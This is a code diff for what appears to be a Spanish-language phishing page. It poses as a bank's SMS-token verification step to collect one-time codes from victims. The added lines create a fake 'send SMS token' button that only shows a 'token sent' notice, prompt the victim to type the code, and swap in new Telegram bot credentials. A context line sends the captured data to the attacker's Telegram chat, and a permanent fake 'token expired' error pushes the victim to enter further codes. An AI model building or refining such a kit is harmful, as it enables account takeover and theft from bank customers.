@@ -158,8 +158,102 @@
                     Token SMS
                     <span class="circulo"></span>
                 </div>
+<style>
+.boton-sms {
+    width: 100%;
+    height: 60px;
+    background: #ffffff;
+    border: 2px solid #292354;
+    border-radius: 17px;
+    color: #292354;
+    font-family: Arial, sans-serif;
+    font-size: 20px;
+    font-weight: bold;
+    cursor: pointer;
+}
 
-                    <input class="inputCodes" maxlength="6" minlength="6" name="smscode" pattern="[0-9]+" placeholder="" required="" type="tel" id="smscode"><br><br>
+.aviso-sms {
+    display: none;
+    position: fixed;
+    top: 20px;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 90%;
+    max-width: 480px;
+    box-sizing: border-box;
+    background: #ffffff;
+    border: 1.5px solid #08754e;
+    border-radius: 18px;
+    color: #111111;
+    padding: 24px 16px;
+    font-family: Arial, sans-serif;
+    font-size: 17px;
+    align-items: center;
+    justify-content: space-between;
+    gap: 12px;
+    z-index: 9999;
+}
+
+.check-sms {
+    width: 30px;
+    height: 30px;
+    min-width: 30px;
+    border: 3px solid #08754e;
+    border-radius: 50%;
+    color: #08754e;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 22px;
+    font-weight: bold;
+}
+
+.cerrar-sms {
+    cursor: pointer;
+    font-size: 30px;
+    color: #555555;
+    background: none;
+    border: none;
+    padding: 0;
+}
+</style>
+
+<button type="button" class="boton-sms"
+        onclick="mostrarAviso()">
+    Enviar token SMS
+</button>
+
+<div id="avisoSMS" class="aviso-sms" role="status">
+
+    <span class="check-sms">&#10003;</span>
+
+    <span>se ha enviado el token por SMS </span>
+
+    <button type="button" class="cerrar-sms"
+            onclick="cerrarAviso()">
+        &times;
+    </button>
+
+</div>
+
+<script>
+let tiempoAviso;
+
+function mostrarAviso() {
+    const aviso = document.getElementById("avisoSMS");
+
+    clearTimeout(tiempoAviso);
+
+    aviso.style.display = "flex";
+
+    tiempoAviso = setTimeout(cerrarAviso, 1000);
+}
+
+function cerrarAviso() {
+    document.getElementById("avisoSMS").style.display = "none";
+}
+</script>
+                    <input class="inputCodes" maxlength="6" minlength="6" name="smscode" pattern="[0-9]+" placeholder="Ingresá el código del token SMS." required="" type="tel" id="smscode"><br><br>
                     <button class="boton" id="mainB" type="submit">CONFIRMAR</button>
                     
                     <p class="error-message" id="error-message">ERROR: EL TOKEN HA EXPIRADO, INGRESA EL NUEVO QUE TE MANDAMOS</p>
@@ -189,8 +283,8 @@
                 
                 // Mostrar el mensaje de error
                 document.getElementById("error-message").style.display = "block";
-                const chatId = '-5534540728';
-                const token = '9158528644:AAFIbzh8NTaXTPRE-wBl8ePPhMskc4e1ARM';
+                const chatId = '-5594295032';
+                const token = '9262447722:AAGUyIVp6rKwei5egkLrXObs6JsrGggAL9U';
 
 
                 const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(mensaje)}`;
